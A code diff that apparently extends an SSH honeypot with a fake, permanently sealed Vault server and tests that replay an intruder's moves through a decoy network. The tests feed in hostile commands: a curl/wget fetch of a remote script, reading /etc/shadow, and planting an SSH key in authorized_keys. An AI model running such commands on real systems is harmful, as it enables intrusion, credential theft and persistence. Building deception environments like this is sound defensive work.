++		if strings.Contains(all, "l") || strings.Contains(all, "a") {
++			b.WriteString("LISTEN 0      128        127.0.0.1:8200       0.0.0.0:*    \nLISTEN 0      128          0.0.0.0:22         0.0.0.0:*    \n")
++		}
++		if !strings.Contains(all, "l") {
++			b.WriteString("ESTAB  0      0         10.20.0.21:22      " + fs.cameFrom() + ":51844\n")
++		}
++		return b.String(), true, true
++	case "dpkg", "apt", "apt-get":
++		if first == "-l" || first == "list" {
++			return "Desired=Unknown/Install/Remove/Purge/Hold\n| Status=Not/Inst/Conf-files/Unpacked/halF-conf/Half-inst/trig-aWait/Trig-pend\n|/ Err?=(none)/Reinst-required (Status,Err: uppercase=bad)\n||/ Name               Version            Architecture Description\n+++-==================-==================-============-=====================================\nii  openssh-server     1:9.2p1-2+deb12u2  amd64        secure shell (SSH) server\nii  vault              1.15.6-1           amd64        Vault is a tool for secrets management\n", true, true
++		}
++	case "top":
++		return fs.boxTop(now, "Tasks: 114 total,   1 running, 113 sleeping,   0 stopped,   0 zombie\n%Cpu(s):  0.2 us,  0.1 sy,  0.0 ni, 99.7 id,  0.0 wa,  0.0 hi,  0.0 si,  0.0 st\nMiB Mem :   1967.5 total,    997.9 free,    504.4 used,    606.8 buff/cache\nMiB Swap:      0.0 total,      0.0 free,      0.0 used.   1463.1 avail Mem\n"), true, true
++	}
++	return "", false, false
++}
++
++// ---------------- the vault ----------------
++
++const vaultUsage = `Usage: vault <command> [args]
++
++Common commands:
++    read        Read data and retrieves secrets
++    write       Write data, configuration, and secrets
++    delete      Delete secrets and configuration
++    list        List data or secrets
++    login       Authenticate locally
++    agent       Start a Vault agent
++    server      Start a Vault server
++    status      Print seal and HA status
++    unwrap      Unwrap a wrapped secret
++
++Other commands:
++    audit                Interact with audit devices
++    auth                 Interact with auth methods
++    debug                Runs the debug command
++    kv                   Interact with Vault's Key-Value storage
++    lease                Interact with leases
++    namespace            Interact with namespaces
++    operator             Perform operator-specific tasks
++    path-help            Retrieve API help for paths
++    policy               Interact with policies
++    print                Prints runtime configurations
++    secrets              Interact with secrets engines
++    ssh                  Initiate an SSH session
++    token                Interact with tokens
++`
++
++const vaultOperatorUsage = `Usage: vault operator <subcommand> [options] [args]
++
++  This command groups subcommands for operators interacting with Vault. Most
++  users will not need to interact with these commands.
++
++Subcommands:
++    generate-root    Generates a new root token
++    init             Initializes a server
++    key-status       Provides information about the active encryption key
++    rekey            Generates new unseal keys
++    rotate           Rotates the underlying encryption key
++    seal             Seals the Vault server
++    step-down        Forces Vault to resign active duty
++    unseal           Unseals the Vault server
++`
++
++const vaultAskKey = "Unseal Key (will be hidden): "
++
++// vaultCmd is the client. Every answer comes from here: there is no server, and
++// nothing behind it to open.
++func (fs *fakeFS) vaultCmd(args []string, stdin string) (string, bool, bool) {
++	fail := func(s string) (string, bool, bool) {
++		fs.stderr = true
++		return s, false, true
++	}
++	var words []string
++	flags := map[string]string{}
++	for _, a := range args {
++		if strings.HasPrefix(a, "-") {
++			k, v, _ := strings.Cut(strings.TrimLeft(a, "-"), "=")
++			flags[k] = v
++		} else {
++			words = append(words, a)
++		}
++	}
++	w := func(i int) string { return at(words, i) }
++	_, v := flags["v"]
++	_, ver := flags["version"]
++	_, help := flags["help"]
++	_, h := flags["h"]
++	switch {
++	case w(0) == "version" || len(words) == 0 && (v || ver):
++		return "Vault v1.15.6 (615cf6f1dce9aa91bc2035ce33b9f689952218f0), built 2024-02-28T17:07:34Z\n", true, true
++	case w(0) == "operator" && (w(1) == "" || help || h):
++		return fail(vaultOperatorUsage)
++	case w(0) == "" || help || h || !strings.Contains(vaultUsage, "\n    "+w(0)+" "):
++		return fail(vaultUsage)
++	}
++	switch addr := fs.vars["VAULT_ADDR"]; {
++	case addr == "":
++		return fail("Error checking seal status: Get \"https://127.0.0.1:8200/v1/sys/seal-status\": http: server gave HTTP response to HTTPS client\n")
++	case strings.TrimSuffix(addr, "/") != vaultAddr && addr != "http://localhost:8200":
++		hopPause(2 * time.Second)
++		_, host, _ := strings.Cut(addr, "://")
++		return fail("Error checking seal status: Get \"" + addr + "/v1/sys/seal-status\": dial tcp " + host + ": connect: connection refused\n")
++	}
++	switch {
++	case w(0) == "status":
++		return fs.vaultStatus(flags["format"] == "json"), false, true // a sealed one exits 2
++	case w(0) == "operator" && w(1) == "unseal":
++		if _, reset := flags["reset"]; reset {
++			fs.shares = nil
++			return fs.vaultStatus(false), true, true
++		}
++		if w(2) != "" {
++			out, ok := fs.vaultUnseal(w(2))
++			return out, ok, true
++		}
++		if !fs.interactive || stdin != "" {
++			return fail("An error occurred attempting to ask for an unseal key. The raw error message\nis shown below, but usually this is because you attempted to pipe a value into\nthe unseal command or you are executing outside of a terminal (tty). You should\nrun the unseal command from a terminal for maximum security. If this is not an\noption, the unseal can be provided as the first argument to the unseal command.\nThe raw error was:\n\nfile descriptor 0 is not a terminal\n")
++		}
++		fs.pend = &pendingInput{kind: "unseal", prompts: []string{vaultAskKey}}
++		return vaultAskKey, true, true
++	case w(0) == "operator" && w(1) == "init":
++		return fail(vaultError("initializing", "PUT", "sys/init", 400, "Vault is already initialized"))
++	case w(0) == "operator" && !strings.Contains(vaultOperatorUsage, "\n    "+w(1)+" "):
++		return fail(vaultOperatorUsage)
++	case w(0) == "server":
++		return fail("Must specify at least one config path using -config\n")
++	}
++	verb, method, path := "making API request", "GET", strings.Join(words[1:], "/")
++	switch w(0) {
++	case "kv":
++		verb, path = "making API request", "sys/internal/ui/mounts/"+w(2)
++	case "read":
++		verb = "reading " + w(1)
++	case "list":
++		verb, path = "listing "+w(1), w(1)+"?list=true"
++	case "write":
++		verb, method, path = "writing data to "+w(1), "PUT", w(1)
++	case "delete":
++		verb, method = "deleting "+w(1), "DELETE"
++	case "login":
++		verb, path = "authenticating", "auth/token/lookup-self"
++	case "token":
++		path = "auth/token/lookup-self"
++	case "secrets":
++		verb, path = "listing secrets engines", "sys/mounts"
++	case "auth":
++		verb, path = "listing enabled authentications", "sys/auth"
++	case "policy":
++		verb, path = "listing policies", "sys/policies/acl?list=true"
++	case "operator":
++		method, path = "PUT", "sys/"+w(1)
++	}
++	return fail(vaultError(verb, method, path, 503, "Vault is sealed"))
++}
++
++func vaultError(verb, method, path string, code int, what string) string {
++	if verb != "making API request" {
++		verb += ": Error making API request"
++	}
++	return fmt.Sprintf("Error %s.\n\nURL: %s %s/v1/%s\nCode: %d. Errors:\n\n* %s\n", verb, method, vaultAddr, path, code, what)
++}
++
++// vaultStatus never says anything but sealed.
++func (fs *fakeFS) vaultStatus(json bool) string {
++	n, nonce := len(fs.shares), "n/a"
++	if n > 0 {
++		h := sha256.Sum256(fs.shares[0])
++		x := hex.EncodeToString(h[:16])
++		nonce = x[:8] + "-" + x[8:12] + "-4" + x[13:16] + "-a" + x[17:20] + "-" + x[20:32]
++	}
++	if json {
++		if n == 0 {
++			nonce = ""
++		}
++		return fmt.Sprintf(`{
++  "type": "shamir",
++  "initialized": true,
++  "sealed": true,
++  "t": %d,
++  "n": %d,
++  "progress": %d,
++  "nonce": "%s",
++  "version": "1.15.6",
++  "build_date": "2024-02-28T17:07:34Z",
++  "migration": false,
++  "recovery_seal": false,
++  "storage_type": "file",
++  "ha_enabled": false,
++  "active_time": "0001-01-01T00:00:00Z"
++}
++`, vaultThreshold, vaultShares, n, nonce)
++	}
++	return fmt.Sprintf(`Key                Value
++---                -----
++Seal Type          shamir
++Initialized        true
++Sealed             true
++Total Shares       %d
++Threshold          %d
++Unseal Progress    %d/%d
++Unseal Nonce       %s
++Version            1.15.6
++Build Date         2024-02-28T17:07:34Z
++Storage Type       file
++HA Enabled         false
++`, vaultShares, vaultThreshold, n, vaultThreshold, nonce)
++}
++
++// vaultUnseal takes one key. As on a real one a wrong key is only found out with
++// the last of the three, which then have to be given again.
++func (fs *fakeFS) vaultUnseal(key string) (string, bool) {
++	bad := func(what string) (string, bool) {
++		fs.stderr = true
++		return vaultError("unsealing", "PUT", "sys/unseal", 400, what), false
++	}
++	key = strings.TrimSpace(key)
++	b, err := hex.DecodeString(key)
++	if err != nil {
++		b, err = base64.StdEncoding.DecodeString(key)
++	}
++	switch {
++	case err != nil || len(b) == 0:
++		return bad("'key' must be a valid hex or base64 string")
++	case len(b) < 16:
++		return bad("invalid key: key is shorter than minimum 16 bytes")
++	case len(b) > vaultShareLen:
++		return bad(fmt.Sprintf("invalid key: key is longer than maximum %d bytes", vaultShareLen))
++	}
++	for _, s := range fs.shares {
++		if bytes.Equal(s, b) {
++			return fs.vaultStatus(false), true
++		}
++	}
++	if len(fs.shares) == vaultThreshold-1 {
++		fs.shares = nil
++		return bad("unable to retrieve stored keys: failed to decrypt keys from storage: cipher: message authentication failed")
++	}
++	fs.shares = append(fs.shares, b)
++	return fs.vaultStatus(false), true
++}
+diff --git a/internal/protocols/strategies/SSH/vault_test.go b/internal/protocols/strategies/SSH/vault_test.go
+new file mode 100644
+index 0000000..4b2aa56
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/vault_test.go
+@@ -0,0 +1,332 @@
++// ATLAS//ICE addition, not part of upstream Beelzebub.
++package SSH
++
++import (
++	"encoding/base64"
++	"fmt"
++	"regexp"
++	"strings"
++	"sync"
++	"testing"
++	"time"
++)
++
++const toVault = "ssh ops@10.20.0.21"
++
++// atVault is a visitor who found the password and used it from the first machine.
++func atVault(t *testing.T, ip string) *shellSession {
++	t.Helper()
++	s := visit(t, ip)
++	sessRun(s, toVault)
++	has(t, sessRun(s, threadVaultPW), "Last login: ")
++	return s
++}
++
++func TestTheMailOpensTheVaultServer(t *testing.T) {
++	threadOn(t)
++	ip := "198.51.100.120"
++	s := visit(t, ip)
++	has(t, sessRun(s, "ssh backup@10.20.0.12"), "You have mail.\n")
++	mail := sessRun(s, "cat /var/mail/backup")
++	pw := pwOf(ip, "nas")
++	has(t, mail, pw, toVault, "@example.com")
++	if s.took != "nas" {
++		t.Errorf("took %q", s.took)
++	}
++	for _, m := range regexp.MustCompile(`@([\w.-]+)`).FindAllStringSubmatch(mail, -1) {
++		if m[1] != "example.com" && m[1] != "10.20.0.21" {
++			t.Errorf("an address that is not reserved: %s", m[1])
++		}
++	}
++	has(t, sessRun(s, toVault), "(yes/no/[fingerprint])? ")
++	has(t, sessRun(s, "yes"), "ops@10.20.0.21's password: ")
++	has(t, sessRun(s, pw), "Linux vault-01 ", "Last login: ")
++	if p := s.prompt("x"); p != "ops@vault-01:~$ " {
++		t.Fatalf("prompt %q", p)
++	}
++	if f := s.facts(""); f["at"] != "ops@vault-01" || f["reached"] != "vault-01" {
++		t.Fatalf("facts %v", f)
++	}
++	has(t, sessRun(s, "w"), "10.20.0.12") // where it came from
++	if out := sessRun(s, "exit"); out != "logout\nConnection to 10.20.0.21 closed.\n" || s.prompt("x") != "backup@nas-01:~$ " {
++		t.Fatalf("%q then %q", out, s.prompt("x"))
++	}
++}
++
++func TestVaultServerFromTheFirstMachine(t *testing.T) {
++	s := atVault(t, "198.51.100.121")
++	has(t, sessRun(s, "w"), machine.LanIP)
++	has(t, sessRun(s, "env"), "SSH_CONNECTION="+machine.LanIP+" 51844 10.20.0.21 22", "VAULT_ADDR=http://127.0.0.1:8200")
++	sessRun(s, "exit")
++	if s.nested() || s.gone {
++		t.Fatal("not back on the first machine")
++	}
++	// it is the same machine whichever way one gets there
++	sessRun(s, toVault)
++	sessRun(s, threadVaultPW)
++	sessRun(s, "echo here > /tmp/a; exit")
++	sessRun(s, "ssh backup@10.20.0.12")
++	sessRun(s, toVault)
++	sessRun(s, "yes")
++	sessRun(s, threadVaultPW)
++	if out := sessRun(s, "cat /tmp/a"); out != "here\n" {
++		t.Fatalf("%q", out)
++	}
++}
++
++func TestVaultServerStaysClosedOtherwise(t *testing.T) {
++	threadOn(t)
++	s := visit(t, "198.51.100.122")
++	for _, pw := range []string{"R3st0rePr0d!", threadVaultPW, pwOf("198.51.100.122", "ps"), pwOf("203.0.113.9", "nas"), ""} {
++		sessRun(s, toVault)
++		sessRun(s, pw)
++		s.cancel()
++		if s.nested() {
++			t.Fatalf("%q let it in", pw)
++		}
++	}
++	for _, who := range []string{"root", "backup", "admin"} {
++		sessRun(s, "ssh "+who+"@10.20.0.21")
++		sessRun(s, pwOf("198.51.100.122", "nas"))
++		s.cancel()
++		if s.nested() {
++			t.Fatalf("%s got in", who)
++		}
++	}
++	if s.did.reached != "" {
++		t.Fatal("counted as arrived")
++	}
++}
++
++// keysOf reads the two keys the way a visitor finds them.
++func keysOf(t *testing.T, s *shellSession) (nas, vlt string) {
++	t.Helper()
++	re := regexp.MustCompile(`Unseal Key \d: (\S+)`)
++	get := func(out string) string {
++		m := re.FindStringSubmatch(out)
++		if m == nil {
++			t.Fatalf("no key in %q", out)
++		}
++		if b, err := base64.StdEncoding.DecodeString(m[1]); err != nil || len(b) != 33 {
++			t.Fatalf("not a share: %q", m[1])
++		}
++		return m[1]
++	}
++	vlt = get(sessRun(s, "cat ~/unseal-4.txt"))
++	sessRun(s, "exit")
++	nas = get(sessRun(s, "ssh backup@10.20.0.12 cat /backup/keys/unseal-2.txt"))
++	sessRun(s, toVault)
++	sessRun(s, threadVaultPW)
++	return nas, vlt
++}
++
++func TestTheVaultStopsAtTwoOfThree(t *testing.T) {
++	s := atVault(t, "198.51.100.123")
++	has(t, sessRun(s, "vault status"), "Sealed             true\n", "Total Shares       5\n", "Threshold          3\n", "Unseal Progress    0/3\n")
++	a, b := keysOf(t, s)
++	if a == b {
++		t.Fatal("the same key twice")
++	}
++	has(t, sessRun(s, "vault operator unseal "+a), "Unseal Progress    1/3\n")
++	has(t, sessRun(s, "vault operator unseal "+a), "Unseal Progress    1/3\n") // the same one does not count twice
++	if out := sessRun(s, "vault operator unseal; echo after"); out != "Unseal Key (will be hidden): " || !s.hidden() {
++		t.Fatalf("%q", out)
++	}
++	has(t, sessRun(s, b), "Unseal Progress    2/3\n", "\nafter\n")
++	has(t, sessRun(s, "vault status"), "Sealed             true\n", "Unseal Progress    2/3\n")
++
++	share := func(n byte) string {
++		k := make([]byte, 33)
++		for i := range k {
++			k[i] = n
++		}
++		return base64.StdEncoding.EncodeToString(k)
++	}
++	for n := byte(1); n < 40; n++ { // any third key
++		out := sessRun(s, "vault operator unseal "+share(n))
++		has(t, out, "Error unsealing: Error making API request.", "message authentication failed")
++		has(t, sessRun(s, "vault status"), "Sealed             true\n", "Unseal Progress    0/3\n")
++		sessRun(s, "vault operator unseal "+a+"; vault operator unseal "+b)
++	}
++	// what is not a key at all does not move the count
++	has(t, sessRun(s, "vault operator unseal hello-there"), "'key' must be a valid hex or base64 string")
++	has(t, sessRun(s, "vault operator unseal aGVsbG8="), "invalid key: key is shorter than minimum 16 bytes")
++	has(t, sessRun(s, "vault status"), "Unseal Progress    2/3\n")
++	has(t, sessRun(s, "vault operator unseal -reset"), "Unseal Progress    0/3\n")
++	if out := sessRun(s, "vault status >/dev/null || echo sealed"); out != "sealed\n" {
++		t.Fatalf("exit status: %q", out)
++	}
++	for _, c := range []string{"vault kv get secret/restore", "vault list secret", "vault secrets list", "vault login x", "vault token lookup"} {
++		has(t, sessRun(s, c), "Code: 503. Errors:\n\n* Vault is sealed\n")
++	}
++	has(t, sessRun(s, "echo "+a+" | vault operator unseal"), "file descriptor 0 is not a terminal")
++	has(t, sessRun(s, "vault frob"), "Usage: vault <command> [args]")
++	has(t, sessRun(s, "vault status -format=json"), `"sealed": true`, `"t": 3`, `"n": 5`)
++}
++
++// Nobody is told where a third key would be.
++func TestNoTextPromisesAThirdKey(t *testing.T) {
++	s := atVault(t, "198.51.100.124")
++	all := sessRun(s, "cat ~/NOTES.txt ~/unseal-4.txt ~/.bash_history /etc/motd /etc/vault.d/vault.hcl")
++	sessRun(s, "exit")
++	all += sessRun(s, "ssh backup@10.20.0.12 'cat /backup/keys/README.txt /backup/keys/unseal-2.txt /var/mail/backup ~/.bash_history'")
++	for _, bad := range []string{"unseal-1", "unseal-3", "unseal-5", "Key 1", "Key 3", "Key 5", "holder", "third"} {
++		if strings.Contains(all, bad) {
++			t.Errorf("%q in %q", bad, all)
++		}
++	}
++}
++
++func TestVaultServerIsItself(t *testing.T) {
++	s := atVault(t, "203.0.113.78")
++	cmds := strings.Split(`uname -a
++hostname -f
++hostname -I
++nproc
++free -h
++free -m
++df -h
++df -hT /
++df
++lscpu
++lsblk
++cat /proc/cpuinfo
++cat /proc/meminfo
++cat /proc/version
++cat /proc/net/tcp
++cat /proc/net/dev
++cat /proc/mounts
++cat /proc/self/status
++cat /etc/os-release
++cat /etc/passwd
++cat /etc/group
++cat /etc/hosts
++cat /etc/fstab
++cat /etc/network/interfaces
++cat /etc/vault.d/vault.hcl
++ip a
++ip -br a
++ip r
++ip n
++ss -tlnp
++ss -tnp
++ps aux
++ps -ef
++ps
++top -bn1
++w
++who
++last
++uptime
++uptime -p
++env
++mount
++systemctl
++systemctl status ssh
++systemctl status vault
++systemctl status nginx
++ls -la /
++ls -la ~
++ls -la /etc
++ls /proc
++ls /usr/bin
++hostnamectl
++dpkg -l
++lsb_release -a
++vault version
++id
++find / -name "*mdadm*"
++which docker mdadm python3 curl`, "\n")
++	for _, c := range cmds {
++		out := sessRun(s, c)
++		for _, bad := range []string{"nas-01.office", "backup-office", "md0", "mdadm", "nfs", "/backup/", "eno1", machine.CPUModel, nasMachine.CPUModel, "nvidia", "NVIDIA", "ubuntu", "Ubuntu", "ollama", "docker", "203.0.113.78", "185.220.101.4", "5.15.0", "nginx ", "SSG-", "smart"} {
++			if strings.Contains(out, bad) && !(c == "cat /etc/hosts" && bad == "nas-01.office") {
++				t.Errorf("%s says %q: %.300q", c, bad, out)
++			}
++		}
++		if strings.Contains(out, "command not found") || out == "" && !strings.HasPrefix(c, "find") && !strings.HasPrefix(c, "which") {
++			t.Errorf("%s: %q", c, out)
++		}
++	}
++	if out := sessRun(s, "nproc; grep -c processor /proc/cpuinfo; hostname -I; id"); out != "2\n2\n10.20.0.21 \nuid=1000(ops) gid=1000(ops) groups=1000(ops)\n" {
++		t.Fatalf("%q", out)
++	}
++	has(t, sessRun(s, "ls -la /home"), "ops ops")
++	has(t, sessRun(s, "du -sh /home/ops"), "/home/ops")
++	// no AI, no answer table, and little installed
++	for _, c := range []string{"sudo id", "curl http://203.0.113.5/x.sh", "wget http://203.0.113.5/x", "python3 -c 'print(1)'", "docker ps", "iptables -L", "mdadm --detail /dev/md0", "whatever --x", "rsync a b", "gcc x.c"} {
++		has(t, sessRun(s, c), "-bash: "+strings.Fields(c)[0]+": command not found")
++	}
++	for _, c := range []string{"cat /etc/shadow", "ls /root", "cd /root", "ls /opt/vault/data", "touch /etc/x", "echo x > /etc/x", "echo x > /backup"} {
++		has(t, sessRun(s, c), "Permission denied")
++	}
++	sessRun(s, "su -")
++	has(t, sessRun(s, "R3st0rePr0d!"), "Authentication failure")
++}
++
++// Nothing leaves it, not even for the other fake machines.
++func TestVaultServerReachesNobody(t *testing.T) {
++	s := atVault(t, "198.51.100.125")
++	for _, c := range []string{"ssh backup@10.20.0.12", "ssh root@10.20.4.15", "ssh 203.0.113.9"} {
++		has(t, sessRun(s, c), "Connection timed out")
++	}
++	if s.asking() {
++		t.Fatal("it asks something")
++	}
++	sessRun(s, "ssh ops@localhost")
++	sessRun(s, "yes")
++	has(t, sessRun(s, threadVaultPW), "Last login")
++	if p := s.prompt("x"); p != "ops@vault-01:~$ " {
++		t.Fatalf("%q", p)
++	}
++}
++
++func TestVaultServerKeepsItsAccountsToItself(t *testing.T) {
++	s := atVault(t, "198.51.100.126")
++	sessRun(s, "mkdir -p ~/.ssh; echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIMk3cT9pLqR2sVbNxYwZdXfGhJkL7mP4rT6vXzB8nXXX me' >> ~/.ssh/authorized_keys")
++	if c, present, _ := acctKeys("ops"); present {
++		t.Fatalf("a key planted on vault-01 reached the account store: %q", c)
++	}
++	sessRun(s, "exit")
++	sessRun(s, "echo k > /tmp/k; echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIMk3cT9pLqR2sVbNxYwZdXfGhJkL7mP4rT6vXzB8nXXX me' > /tmp/k.pub")
++	has(t, sessRun(s, "ssh -i /tmp/k ops@10.20.0.21"), "Last login") // but it opens there
++	sessRun(s, "exit")
++	if out := sessRun(s, "ssh -i /tmp/k ops@10.20.0.21 hostname"); out != "vault-01\n" || s.facts("")["reached"] != "vault-01" {
++		t.Fatalf("%q %v", out, s.facts(""))
++	}
++}
++
++// Somebody is on nas-01 already: the admin whose ssh shows in w on the first machine.
++func TestTheAdminIsOnTheNAS(t *testing.T) {
++	s := visit(t, "198.51.100.127")
++	sessRun(s, "ssh backup@10.20.0.12")
++	out := sessRun(s, "w")
++	has(t, out, "2 users", "backup   pts/0    "+machine.LanIP, "backup   pts/1    "+machine.LanIP)
++	has(t, sessRun(s, "who"), "pts/0", "pts/1")
++	has(t, sessRun(s, "ps aux"), "sshd: backup@pts/0", "sshd: backup@pts/1")
++}
++
++// Several visitors of the same address, on all three machines at once.
++func TestVaultServerAndManyVisitors(t *testing.T) {
++	var wg sync.WaitGroup
++	for i := 0; i < 6; i++ {
++		wg.Add(1)
++		go func(i int) {
++			defer wg.Done()
++			s := newShellSession(fmt.Sprintf("many%d", i), "root", "198.51.100.128")
++			for n := 0; n < 8; n++ {
++				for _, c := range []string{"ssh backup@10.20.0.12", "yes", toVault, "yes", threadVaultPW, "vault status", "w", "exit", "exit", toVault, "yes", threadVaultPW, "vault operator unseal -reset", "exit"} {
++					sessRun(s, c)
++				}
++				s.cancel()
++			}
++		}(i)
++	}
++	done := make(chan struct{})
++	go func() { wg.Wait(); close(done) }()
++	select {
++	case <-done:
++	case <-time.After(30 * time.Second):
++		t.Fatal("they wait for each other")
++	}
++}
